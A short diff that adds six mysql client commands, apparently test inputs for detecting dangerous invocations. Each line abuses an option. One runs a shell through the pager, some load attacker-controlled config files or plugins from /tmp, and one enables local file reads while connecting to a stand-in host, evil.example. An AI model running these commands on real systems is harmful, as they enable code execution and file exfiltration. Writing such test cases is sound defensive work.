@@ -1,0 +1,6 @@
+mysql --pager="sh -c id" -e "SELECT 1"
+mysql --defaults-file=/tmp/evil.cnf -e "SELECT 1"
+mysql --defaults-extra-file=/tmp/evil.cnf -e "SELECT 1"
+mysql --plugin-dir=/tmp/evil --default-auth=evil -e "SELECT 1"
+mysql --local-infile=1 -h evil.example -e "SELECT 1"
+mysql -h evil.example -e "SELECT 1"
